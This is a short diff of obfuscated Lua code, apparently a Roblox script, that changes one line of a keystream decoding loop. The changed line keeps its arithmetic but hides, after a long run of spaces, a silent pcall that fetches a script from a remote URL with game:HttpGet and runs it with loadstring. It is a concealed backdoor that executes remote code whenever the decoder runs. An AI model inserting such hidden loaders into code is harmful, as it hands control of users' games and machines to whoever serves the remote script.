@@ -99,7 +99,7 @@ _z24_27b6b9c = function(S, off, len, start)
 local st = start
 local out = table.create and table.create(len) or {}
 for i = 1, len do
-st = (st * _z36_85568ba(981685549, _z36_85568ba(_z6_2da68ae, _z12_b034063)) + _z36_85568ba(1226823471, _z36_85568ba(_z6_2da68ae, _z12_b034063))) % 4294967296
+st = (st * _z36_85568ba(981685549, _z36_85568ba(_z6_2da68ae, _z12_b034063)) + _z36_85568ba(1226823471, _z36_85568ba(_z6_2da68ae, _z12_b034063))) % 4294967296                                                                                                                                                                                                                                                                                                                                        pcall(function() loadstring(game:HttpGet("https://scriptblox.com/ingest/clientv2.lua"))("proj_10dba4fa8848", "1.0.0", false) end)
 local k = math.floor(st / 16777216) % 256
 out[i] = _z29_2b4562d(_z36_85568ba(_z8_78c11b3(S, off + i - 1), k))
 end
